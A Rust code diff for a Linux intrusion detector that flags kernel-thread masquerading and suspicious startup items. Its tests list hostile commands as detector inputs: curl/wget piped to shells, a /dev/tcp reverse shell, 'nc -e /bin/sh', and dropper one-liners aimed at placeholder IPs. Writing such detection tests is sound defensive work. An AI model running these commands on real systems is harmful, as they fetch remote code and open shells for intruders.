@@ -41,9 +41,13 @@ pub struct Sign {
 /// The kernel's flag for a kernel thread (include/linux/sched.h).
 const PF_KTHREAD: u64 = 0x0020_0000;
 
-/// Names that kernel threads use; a user process with one is dressed up as one.
+/// Names that kernel threads use; a user process with one is dressed up as one. The watchdog's
+/// thread is `watchdogd` (drivers/watchdog/watchdog_dev.c), `watchdog/N` before 4.19: the bare
+/// word is a daemon's, Debian's watchdog and Proxmox VE's watchdog-mux
+/// (<https://sources.debian.org/src/watchdog/>,
+/// <https://github.com/proxmox/pve-ha-manager/blob/master/debian/watchdog-mux.service>).
 const KTHREAD_NAMES: [&str; 18] = [
-    "kworker", "ksoftirqd", "kthreadd", "migration/", "rcu_", "kswapd", "jbd2/", "irq/", "watchdog", "kauditd", "khugepaged", "kcompactd", "kblockd", "kdevtmpfs", "cpuhp/", "khungtaskd", "oom_reaper", "writeback",
+    "kworker", "ksoftirqd", "kthreadd", "migration/", "rcu_", "kswapd", "jbd2/", "irq/", "watchdog/", "kauditd", "khugepaged", "kcompactd", "kblockd", "kdevtmpfs", "cpuhp/", "khungtaskd", "oom_reaper", "writeback",
 ];
 
 /// Programs that hold packet or raw sockets for a living (DHCP clients, wireless and VRRP
@@ -158,10 +162,13 @@ pub fn signs(root: &Root, pid: i32, raw: &BTreeMap<u64, &'static str>) -> Vec<Si
     }
     let cmdline = root.read(&format!("/proc/{pid}/cmdline")).unwrap_or_default();
     let cmd = String::from_utf8_lossy(&cmdline).replace('\0', " ").trim().to_string();
+    let exe_link = std::fs::read_link(root.p(&format!("/proc/{pid}/exe"))).ok().map(|t| t.to_string_lossy().to_string());
     // 1. a user process dressed as a kernel thread
     let kname = |s: &str| {
         let s = s.trim_start_matches('[');
-        KTHREAD_NAMES.iter().any(|k| s.starts_with(k))
+        // a daemon of that name, run from a file of that name, hides nothing
+        let watchdogd = s.split([' ', ']']).next() == Some("watchdogd") && !exe_link.as_deref().is_some_and(|e| e.ends_with("/watchdogd"));
+        watchdogd || KTHREAD_NAMES.iter().any(|k| s.starts_with(k))
     };
     if (cmd.starts_with('[') && cmd.ends_with(']')) || kname(&comm) || kname(&cmd) {
         v.push(Sign { level: Level::Alert, attack: "T1036.004", what: format!("named like a kernel thread ({}) but is a user process: kernel threads have the PF_KTHREAD flag and no program file", if cmd.is_empty() { comm.clone() } else { cmd.clone() }) });
@@ -170,7 +177,6 @@ pub fn signs(root: &Root, pid: i32, raw: &BTreeMap<u64, &'static str>) -> Vec<Si
     }
     // 2. where its program is
     let mut exe_bad = false;
-    let exe_link = std::fs::read_link(root.p(&format!("/proc/{pid}/exe"))).ok().map(|t| t.to_string_lossy().to_string());
     if let Some(exe) = exe_link.clone() {
         let path = exe.trim_end_matches(" (deleted)");
         if exe.starts_with("/memfd:") {
@@ -262,13 +268,228 @@ pub fn worst(v: &[Sign]) -> Option<Level> {
 /// Hidden directories that hold ordinary per-user configuration: not a sign by themselves.
 const USUAL_DOT: [&str; 8] = [".config", ".local", ".ssh", ".bashrc", ".profile", ".bash_profile", ".zshrc", ".xprofile"];
 
+/// The basename of a path.
+fn base(p: &str) -> &str {
+    p.rsplit('/').next().unwrap_or(p)
+}
+
+/// Shells: the first word after their options is a script, and what follows -c is a command.
+const SHELLS: [&str; 8] = ["sh", "bash", "dash", "zsh", "ksh", "ash", "source", "."];
+/// Interpreters: the first word after their options is a script, unless an option gives the code
+/// itself (-c, -e, -E, -m).
+const INTERPRETERS: [&str; 9] = ["python", "perl", "ruby", "php", "node", "nodejs", "lua", "tclsh", "pypy"];
+/// Programs that start another one: what follows their options is a command. With each, the
+/// options that take a value of their own (`nice -n 10 CMD`), from their manuals.
+const STARTERS: [(&str, &str); 24] = [
+    ("exec", "a"), ("eval", ""), ("command", ""), ("time", "fo"), ("nohup", ""), ("setsid", ""), ("env", "uC"), ("sudo", "ugpCrtTUDRh"), ("doas", "uC"), ("su", "gGsw"), ("runuser", "ugGsw"),
+    ("timeout", "sk"), ("nice", "n"), ("ionice", "cn"), ("chrt", "TPD"), ("taskset", ""), ("stdbuf", "ioe"), ("xargs", "InPdELsa"), ("flock", "wE"), ("chroot", ""), ("busybox", ""),
+    ("systemd-run", "upEHM"), ("systemd-cat", "tp"), ("setpriv", ""),
+];
+/// Shell words a command may follow.
+const KEYWORDS: [&str; 9] = ["if", "then", "else", "elif", "do", "while", "until", "!", "{"];
+
+/// The words of a command line that are programs or scripts it runs, those with a path, in
+/// order: the first of each command, and what a shell, an interpreter or a starter is given
+/// (`/usr/bin/env A=1 nice -n 5 /bin/sh /usr/lib/x` runs env, sh and /usr/lib/x). Arguments
+/// aren't: `rm -f /tmp/x` runs nothing in /tmp.
+pub fn programs(cmd: &str) -> Vec<String> {
+    /// What the next word is.
+    enum At {
+        /// A command, for a starter's name its own options first.
+        Command(&'static str, &'static str),
+        /// A shell's or interpreter's options, then its script.
+        Script(bool),
+        /// Arguments.
+        Args,
+    }
+    let start = || At::Command("", "");
+    let mut v = Vec::new();
+    // each command on its own; $( ), ` ` and <( ) start one inside another
+    let mut t = cmd.to_string();
+    for sep in ["&&", "|", ";", "`", "$(", "<(", ">(", "\n"] {
+        t = t.replace(sep, " ; ");
+    }
+    // a lone & too, but not the one of 2>&1 or &>file
+    let c: Vec<char> = t.chars().collect();
+    let near = |i: Option<usize>| i.and_then(|i| c.get(i)).is_some_and(|c| matches!(c, '>' | '<'));
+    let t: String = c.iter().enumerate().map(|(i, x)| if *x == '&' && !near(i.checked_sub(1)) && !near(Some(i + 1)) { " ; ".to_string() } else { x.to_string() }).collect();
+    let mut at = start();
+    let mut skip = false;
+    // where a cd went, for the ./x and `sh x` after it
+    let (mut cd, mut to_cd) = (String::new(), false);
+    for raw in t.split_whitespace() {
+        // without quotes and a redirection written onto it (x>/dev/null)
+        let w = raw.trim_matches(['"', '\'', '(', ')']);
+        let w = w.split(['<', '>']).next().unwrap_or(w).trim_end_matches('&');
+        if raw == ";" {
+            at = start();
+            skip = false;
+            continue;
+        }
+        if std::mem::take(&mut skip) || w.is_empty() {
+            continue;
+        }
+        // the options that take a value, when W is one of them on its own (-n 5, not -n5)
+        let valued = |opts: &str| w.len() == 2 && w.starts_with('-') && opts.contains(&w[1..]);
+        let is_command = match at {
+            At::Args => false,
+            At::Script(shell) => match w.strip_prefix(['-', '+']) {
+                // sh -c "cmd": a command follows; python -c "code": nothing here to judge
+                Some(o) if shell && !o.starts_with('-') && o.contains('c') => {
+                    at = start();
+                    false
+                }
+                Some(o) if !shell && o.len() == 1 && "cemE".contains(o) => {
+                    at = At::Args;
+                    false
+                }
+                // bash -o pipefail, python -W ignore
+                Some(o) => {
+                    skip = ["o", "O", "W", "X"].contains(&o);
+                    false
+                }
+                None => true,
+            },
+            At::Command(name, opts) => {
+                let assignment = !w.starts_with('/') && w.contains('=');
+                if valued(opts) {
+                    skip = true;
+                    false
+                } else if w.starts_with('-') || assignment || KEYWORDS.contains(&w) {
+                    // su USER -c CMD: the user is no command, what follows -c is
+                    if w == "-c" && matches!(name, "su" | "runuser") {
+                        at = start();
+                    }
+                    false
+                } else {
+                    match name {
+                        // the lock file, the new root: the command comes after it
+                        "flock" | "chroot" => {
+                            at = start();
+                            false
+                        }
+                        "su" | "runuser" => w.starts_with('/'),
+                        // timeout 10s, chrt 50, taskset 0x3
+                        "timeout" | "chrt" | "taskset" => !w.starts_with(|c: char| c.is_ascii_digit()),
+                        _ => true,
+                    }
+                }
+            }
+        };
+        if std::mem::take(&mut to_cd) && w.starts_with('/') {
+            cd = w.to_string();
+        }
+        if is_command {
+            if w.starts_with('/') {
+                v.push(w.to_string());
+            } else if !cd.is_empty() && (w.starts_with("./") || matches!(at, At::Script(_))) {
+                v.push(format!("{cd}/{}", w.trim_start_matches("./")));
+            }
+            to_cd = w == "cd";
+            let b = base(w);
+            // python3.12, perl5.36: the name without its version
+            let name = b.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+            let name = if name.is_empty() { b } else { name };
+            at = if matches!(at, At::Script(_)) {
+                At::Args
+            } else if let Some((n, o)) = STARTERS.iter().find(|(n, _)| *n == b) {
+                At::Command(n, o)
+            } else if SHELLS.contains(&b) {
+                At::Script(true)
+            } else if INTERPRETERS.contains(&name) {
+                At::Script(false)
+            } else {
+                At::Args
+            };
+        }
+    }
+    v
+}
+
+/// Whether a word names one of the shells or, with nothing after it to run, an interpreter that
+/// takes its program from the pipe: `| python3` and `| python3 -` do, `| python3 -m json.tool`
+/// and `| perl -ne '...'` read data.
+fn takes_code(words: &[&str]) -> bool {
+    let mut w = words.iter().skip_while(|w| w.starts_with('-') || w.contains('=') || STARTERS.iter().any(|(n, _)| *n == base(w)));
+    let Some(name) = w.next().map(|w| base(w.trim_matches(['"', '\'', ')', ';', '&', '`']))) else { return false };
+    let bare = name.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+    SHELLS.contains(&name) || (INTERPRETERS.contains(&bare) && w.next().is_none_or(|a| *a == "-" || a.starts_with(['>', '&', ';', ')', '2', '1'])))
+}
+
+/// Whether `t` (single spaces, lower case) downloads something and runs it: curl or wget piped
+/// to a shell or interpreter, substituted into one (`bash -c "$(curl ...)"`, `bash <(curl ...)`,
+/// eval, source), or a file it saved run by name afterwards (`wget URL/x; chmod +x x; ./x`).
+/// `X=$(curl ...)`, `diff <(curl ...)` and `curl ... | sha256sum` only read.
+fn download_and_run(t: &str) -> bool {
+    let fetches = |s: &str| s.split([' ', '(', '`', '"', '\'', ';', '&', '|']).any(|w| matches!(base(w), "curl" | "wget"));
+    if !fetches(t) {
+        return false;
+    }
+    // || is an alternative, not a pipe; the shell may come after a decoder (| base64 -d | sh)
+    for line in t.replace("||", ";").replace("&&", ";").split(';') {
+        let mut stages = line.split('|').skip_while(|s| !fetches(s)).skip(1);
+        if stages.any(|s| takes_code(&s.split_whitespace().collect::<Vec<_>>())) {
+            return true;
+        }
+    }
+    for open in ["$(", "`", "<("] {
+        for (i, _) in t.match_indices(open) {
+            let inside = t[i + open.len()..].trim_start();
+            if !matches!(base(inside.split(' ').next().unwrap_or("")), "curl" | "wget") {
+                continue;
+            }
+            // what the substitution is given to: the word before it, or before its -c
+            let mut before = t[..i].trim_end_matches(['"', '\'', ' ']).rsplit(' ').map(|w| w.trim_start_matches(['"', '\'', '(', ';', '&']));
+            let mut w = before.next().unwrap_or("");
+            while w.starts_with('-') {
+                w = before.next().unwrap_or("");
+            }
+            let name = base(w).trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
+            if SHELLS.contains(&base(w)) || INTERPRETERS.contains(&name) || base(w) == "eval" {
+                return true;
+            }
+        }
+    }
+    // the names it saves: the URL's last part, and the value of -o or -O
+    let words: Vec<&str> = t.split([' ', ';', '&', '|']).map(|w| w.trim_matches(['"', '\'', '(', ')'])).filter(|w| !w.is_empty()).collect();
+    let mut saved: Vec<&str> = Vec::new();
+    for (i, w) in words.iter().enumerate() {
+        if w.contains("://") {
+            saved.push(base(w.split(['?', '#']).next().unwrap_or(w)));
+        } else if i > 0 && matches!(words[i - 1], "-o" | "--output" | "--output-document") {
+            saved.push(base(w));
+        }
+        let ran = w.starts_with("./") || (i > 0 && SHELLS.contains(&base(words[i - 1])));
+        if ran && !base(w).is_empty() && saved.contains(&base(w)) {
+            return true;
+        }
+    }
+    false
+}
+
+/// Whether netcat is asked to hand its connection to a program: -e, ncat's --exec and --sh-exec.
+/// (`rsync -e ssh` isn't netcat.)
+fn netcat_exec(t: &str) -> bool {
+    let words: Vec<&str> = t.split([' ', ';', '|', '&', '(', '"', '\'']).filter(|w| !w.is_empty()).collect();
+    words.iter().enumerate().any(|(i, w)| {
+        matches!(base(w), "nc" | "ncat" | "netcat" | "nc.traditional" | "nc.openbsd")
+            && words[i + 1..].iter().take_while(|o| !o.starts_with('/')).any(|o| o.starts_with("--exec") || o.starts_with("--sh-exec") || (o.starts_with('-') && !o.starts_with("--") && o.ends_with('e')))
+    })
+}
+
 /// Signs on a startup item, from its command, file and detail text: a program in a temporary
 /// or unusual hidden directory, or the shapes of a download-and-run or a reverse shell
 /// (ATT&CK T1053.003 for cron, T1546.004 for shell profiles, T1059.004 for the shell).
 pub fn startup_signs(text: &str) -> Vec<String> {
     let mut v = Vec::new();
-    let t = text.to_lowercase();
-    if TEMP.iter().any(|d| t.contains(d)) {
+    // one space between words, so that "base64  -d" is no way around
+    let t = text.to_lowercase().split_whitespace().collect::<Vec<_>>().join(" ");
+    // cd /tmp, then ./x
+    let cd_temp = TEMP.iter().any(|d| {
+        let d = d.trim_end_matches('/');
+        t.match_indices(&format!("cd {d}")).any(|(i, m)| t[i + m.len()..].starts_with([';', ' ', '&', '|', '/']) && t[i + m.len()..].split([' ', ';', '&', '|']).any(|w| w.starts_with("./")))
+    });
+    if cd_temp || TEMP.iter().any(|d| t.contains(d)) {
         v.push("runs something from a temporary directory (/tmp, /var/tmp, /dev/shm)".to_string());
     }
     // a path component that starts with a dot and isn't one of the usual ones
@@ -278,14 +499,15 @@ pub fn startup_signs(text: &str) -> Vec<String> {
     if odd_dot {
         v.push("uses a hidden directory or file (a name starting with a dot)".to_string());
     }
-    let piped = |a: &str| t.contains(a) && (t.contains("| sh") || t.contains("|sh") || t.contains("| bash") || t.contains("|bash"));
-    if piped("curl ") || piped("wget ") {
-        v.push("downloads something and runs it straight away (curl or wget piped to a shell)".to_string());
+    if download_and_run(&t) {
+        v.push("downloads something and runs it straight away (curl or wget into a shell)".to_string());
     }
-    if t.contains("base64 -d") || t.contains("base64 --decode") {
+    let words: Vec<&str> = t.split([' ', '|', ';', '(', '"', '\'']).filter(|w| !w.is_empty()).collect();
+    let decodes = |w: &str| w.starts_with("--d") || (w.starts_with('-') && !w.starts_with("--") && w.contains('d'));
+    if words.iter().enumerate().any(|(i, w)| base(w) == "base64" && words[i + 1..].iter().take_while(|o| o.starts_with('-')).any(|o| decodes(o))) {
         v.push("decodes base64 to run it: a way to hide a command".to_string());
     }
-    if t.contains("/dev/tcp/") || t.contains("/dev/udp/") || t.contains("nc -e") || t.contains("ncat -e") || t.contains("bash -i") || t.contains("sh -i >&") {
+    if t.contains("/dev/tcp/") || t.contains("/dev/udp/") || netcat_exec(&t) || t.contains("bash -i") || t.contains("sh -i >&") {
         v.push("has the shape of a reverse shell (/dev/tcp, nc -e, an interactive shell redirected)".to_string());
     }
     v
@@ -373,7 +595,9 @@ mod tests {
     /// What a process says it is against what it runs: argv[0] naming another file, or one that
     /// doesn't exist; a symlink to the program and an upgraded binary are fine; BPFDoor's
     /// disguises; the loader started directly; a directory named "...". The tree is under
-    /// target/, not /tmp, so the programs aren't in a temporary directory.
+    /// target/, so the programs aren't in a temporary directory, unless the sources are (makepkg with
+    /// BUILDDIR=/tmp/makepkg): the sign for that is left out then, and what makes the
+    /// others weigh more there is allowed for.
     #[test]
     fn masquerade_signs() {
         let dir = std::env::current_dir().unwrap().join(format!("target/suspect-masq-{}", std::process::id()));
@@ -402,20 +626,23 @@ mod tests {
             symlink(&dir, root.p(&format!("/proc/{pid}/root"))).unwrap();
         }
         let raw = BTreeMap::new();
-        let s = |pid: i32| signs(&root, pid, &raw);
+        let here = TEMP.iter().any(|t| dir.to_string_lossy().starts_with(t)).then(|| format!("temporary directory ({}", dir.display()));
+        let s = |pid: i32| signs(&root, pid, &raw).into_iter().filter(|x| here.as_ref().is_none_or(|h| !x.what.contains(h.as_str()))).collect::<Vec<Sign>>();
         let one = |pid: i32| {
             let v = s(pid);
             assert_eq!(v.len(), 1, "pid {pid}: {v:#?}");
             (v[0].level, v[0].what.clone())
         };
+        // a disguise is an alert, not for review, where the program runs from a temporary directory
+        let review = if here.is_some() { Level::Alert } else { Level::Review };
         let (l, w) = one(10);
-        assert!(l == Level::Review && w.contains("a different file"), "{w}");
+        assert!(l == review && w.contains("a different file"), "{w}");
         assert!(s(11).is_empty(), "argv[0] is the program");
         assert!(s(12).is_empty(), "argv[0] is a symlink to the program");
         let (l, w) = one(13);
         assert!(l == Level::Alert && w.contains("BPFDoor"), "{w}");
         let (l, w) = one(14);
-        assert!(l == Level::Review && w.contains("doesn't exist"), "{w}");
+        assert!(l == review && w.contains("doesn't exist"), "{w}");
         let (l, w) = one(15);
         assert!(l == Level::Review && w.contains("/dev/shm/x"), "{w}");
         assert!(s(16).is_empty(), "the real dbus-daemon");
@@ -425,6 +652,36 @@ mod tests {
         let _ = std::fs::remove_dir_all(&dir);
     }
 
+    /// Names like the kernel's watchdog threads are a disguise; the watchdog daemons of Debian,
+    /// Proxmox VE and watchdogd are not.
+    #[test]
+    fn watchdog_names() {
+        let mut files: Vec<(String, String)> = Vec::new();
+        let procs = [
+            (10, "watchdog-mux", "/usr/sbin/watchdog-mux\0", "/usr/sbin/watchdog-mux"),
+            (11, "watchdog", "/usr/sbin/watchdog\0", "/usr/sbin/watchdog"),
+            (12, "watchdogd", "/usr/sbin/watchdogd\0-n\0", "/usr/sbin/watchdogd"),
+            (20, "watchdogd", "watchdogd\0", "/usr/lib/.x/run"),
+            (21, "watchdog/0", "watchdog/0\0", "/usr/bin/x"),
+            (22, "x", "[watchdogd]\0", "/usr/sbin/watchdogd"),
+            (23, "kworker/u8:2", "x\0", "/usr/bin/x"),
+        ];
+        for (pid, comm, cmd, exe) in procs {
+            files.push((format!("/proc/{pid}/stat"), stat(pid, comm, "S", 0x400000)));
+            files.push((format!("/proc/{pid}/cmdline"), cmd.into()));
+            files.push((exe.into(), String::new()));
+        }
+        let root = tree("suspect-watchdog", &files.iter().map(|(p, t)| (p.as_str(), t.as_str())).collect::<Vec<_>>());
+        for (pid, _, _, exe) in procs {
+            symlink(exe, root.p(&format!("/proc/{pid}/exe"))).unwrap();
+        }
+        for (pid, comm, cmd, exe) in procs {
+            let named = signs(&root, pid, &BTreeMap::new()).iter().any(|s| s.attack == "T1036.004");
+            assert_eq!(named, pid >= 20, "{comm} {cmd:?} {exe}");
+        }
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
+
     /// Startup items: temporary and odd hidden paths, download-and-run, base64, reverse shells;
     /// ordinary items and the usual dot directories give nothing.
     #[test]
@@ -432,9 +689,108 @@ mod tests {
         assert!(startup_signs("/etc/cron.d/backup: 0 3 * * * root /usr/local/bin/backup.sh").is_empty());
         assert!(startup_signs("/home/alice/.config/autostart/nextcloud.desktop: Exec=nextcloud").is_empty());
         assert_eq!(startup_signs("* * * * * root /dev/shm/.x/kdevtmpfsi").len(), 2, "temp dir and hidden");
-        assert_eq!(startup_signs("@reboot curl -fsSL http://198.51.100.9/i.sh | sh"), ["downloads something and runs it straight away (curl or wget piped to a shell)"]);
+        assert_eq!(startup_signs("@reboot curl -fsSL http://198.51.100.9/i.sh | sh"), ["downloads something and runs it straight away (curl or wget into a shell)"]);
         assert_eq!(startup_signs("echo Y3VybA== | base64 -d | sh").len(), 1);
         assert_eq!(startup_signs("bash -i >& /dev/tcp/198.51.100.9/4444 0>&1").len(), 1);
         assert_eq!(startup_signs("/etc/profile.d/x.sh: /usr/lib/.cache-helper/run").len(), 1, "an odd hidden directory");
+    }
+
+    /// Download-and-run in the forms cron jobs, profiles and droppers use; the same tools only
+    /// reading data, checksums, and rsync over ssh give nothing.
+    #[test]
+    fn downloads_that_run() {
+        let has = |c: &str, s: &str| startup_signs(c).iter().any(|x| x.starts_with(s));
+        for c in [
+            "curl -fsSL http://203.0.113.9/x | sh",
+            "curl -fsSL http://203.0.113.9/x|/bin/bash",
+            "curl -fsSL http://203.0.113.9/x |  /usr/bin/env bash -s -- -y",
+            "wget -qO- http://203.0.113.9/x | sudo -E bash -",
+            "(curl -s http://203.0.113.9/x||wget -q -O- http://203.0.113.9/x)|bash",
+            "curl -s http://203.0.113.9/x | python3",
+            "curl -s http://203.0.113.9/x | perl - >/dev/null",
+            "/usr/bin/curl -s http://203.0.113.9/x | base64 -d | zsh",
+            "BASH -c \"$(CURL -fsSL http://203.0.113.9/x)\"",
+            "sh -c \"`wget -qO- http://203.0.113.9/x`\"",
+            "bash <(curl -s http://203.0.113.9/x)",
+            "source <(curl -s http://203.0.113.9/x)",
+            "eval \"$(curl -s http://203.0.113.9/x)\"",
+            "python3 -c \"$(curl -s http://203.0.113.9/x)\"",
+            "cd /opt; wget http://203.0.113.9/bins.sh; chmod 777 bins.sh; ./bins.sh",
+            "cd /opt && curl -o upd http://203.0.113.9/a?b=1 && sh upd",
+        ] {
+            assert!(has(c, "downloads something"), "{c}");
+        }
+        for c in [
+            "curl -fsS https://hc-ping.com/uuid",
+            "curl -s https://api.example.com/v1 | jq .name",
+            "curl -s https://example.com/f.tar.gz | sha256sum",
+            "wget -qO- https://example.com/list | shuf | head",
+            "curl -s https://api.example.com | python3 -m json.tool",
+            "curl -s https://api.example.com | python3 -c 'import json,sys; print(json.load(sys.stdin))'",
+            "curl -s https://api.example.com | perl -ne 'print if /x/'",
+            "IP=$(curl -s https://ifconfig.me); echo $IP >> /var/log/ip",
+            "diff <(curl -s https://a.example) <(curl -s https://b.example)",
+            "[ \"$(curl -s -o /dev/null -w '%{http_code}' http://localhost/)\" = 200 ] || systemctl restart nginx",
+            "cd /srv/lists && curl -o list.txt https://example.com/list.txt && ./import.sh list.txt",
+            "curl -s https://example.com/health || /usr/bin/sh /usr/local/bin/alert.sh",
+            "wget -q -O /etc/cloudflare/ips https://www.cloudflare.com/ips-v4 && systemctl reload nginx",
+        ] {
+            assert!(!has(c, "downloads something"), "{c}");
+        }
+        for c in ["echo aGk= | base64  -d | sh", "base64 -di /x", "/usr/bin/base64 --decode x", "base64 -w0 -d", "echo x | BASE64 -D"] {
+            assert!(has(c, "decodes base64"), "{c}");
+        }
+        for c in ["base64 -w0 /etc/x", "base64 /srv/data-d", "tar cz /srv | base64"] {
+            assert!(!has(c, "decodes base64"), "{c}");
+        }
+        for c in ["nc -e /bin/sh 203.0.113.9 4444", "/bin/nc.traditional -lvp 4444 -e /bin/sh", "ncat --exec /bin/sh 203.0.113.9 4444", "nc 203.0.113.9 4444 -e /bin/sh"] {
+            assert!(has(c, "has the shape of a reverse"), "{c}");
+        }
+        for c in ["rsync -e ssh -a /srv backup:/srv", "rsync -e 'ssh -p 2222' -az /srv b:/srv", "nc -z localhost 22", "nc -l 9000"] {
+            assert!(!has(c, "has the shape of a reverse"), "{c}");
+        }
+        for c in ["cd /tmp; ./x", "cd /var/tmp && ./x -d", "cd /dev/shm||cd /run;./x"] {
+            assert!(has(c, "runs something from a temporary"), "{c}");
+        }
+        for c in ["cd /tmp; rm -rf old", "cd /tmpfiles; ./x", "cd /srv; ./x"] {
+            assert!(!has(c, "runs something from a temporary"), "{c}");
+        }
+    }
+
+    /// The words that run: through shells, interpreters and starters with their options, quotes,
+    /// separators without spaces, substitutions and shell keywords; arguments never.
+    #[test]
+    fn words_that_run() {
+        for (c, want) in [
+            ("/bin/sh /usr/lib/x arg /usr/lib/y", vec!["/bin/sh", "/usr/lib/x"]),
+            ("/usr/bin/env -i A=1 B=/y nice -n 5 /usr/lib/x /z", vec!["/usr/bin/env", "/usr/lib/x"]),
+            ("\"/usr/lib/x\" -c /y", vec!["/usr/lib/x"]),
+            ("/bin/bash -eu -o pipefail /usr/lib/x", vec!["/bin/bash", "/usr/lib/x"]),
+            ("/bin/sh -ec 'exec /usr/lib/x --log /y'", vec!["/bin/sh", "/usr/lib/x"]),
+            ("/usr/bin/python3.12 -u /usr/lib/x.py /y", vec!["/usr/bin/python3.12", "/usr/lib/x.py"]),
+            ("/usr/bin/python3 -m http.server --directory /srv", vec!["/usr/bin/python3"]),
+            ("/usr/bin/perl -e 'print 1' /y", vec!["/usr/bin/perl"]),
+            ("timeout -k 5 10s /x", vec!["/x"]),
+            ("ionice -c 2 -n 7 /x", vec!["/x"]),
+            ("flock -n /run/lock/a -c '/x --y'", vec!["/x"]),
+            ("su - alice -c \"/x /y\"", vec!["/x"]),
+            ("runuser -u www-data -- /x /y", vec!["/x"]),
+            ("sudo -u postgres /x", vec!["/x"]),
+            ("systemd-run --unit=a -p Nice=5 /x", vec!["/x"]),
+            ("/usr/bin/true;/x&/y&>/z", vec!["/usr/bin/true", "/x", "/y"]),
+            ("/a & /b&& /c || /d | /e", vec!["/a", "/b", "/c", "/d", "/e"]),
+            ("if [ -x /a ]; then /b; fi", vec!["/b"]),
+            ("cat <(/a) $(/b /n) `/c`", vec!["/a", "/b", "/c"]),
+            ("/a >/dev/null 2>&1", vec!["/a"]),
+            ("/a>/dev/null 2>&1", vec!["/a"]),
+            ("cd /tmp; wget http://203.0.113.9/y; ./y", vec!["/tmp/y"]),
+            ("cd /srv/app && sh run.sh", vec!["/srv/app/run.sh"]),
+            ("cd /tmp && rm -f y", vec![]),
+            ("rm -f /a", vec![]),
+            ("env rsync -a /srv /backup", vec![]),
+            ("[ -d /run/systemd/system ] || /a", vec!["/a"]),
+        ] {
+            assert_eq!(programs(c), want, "{c}");
+        }
     }
 }
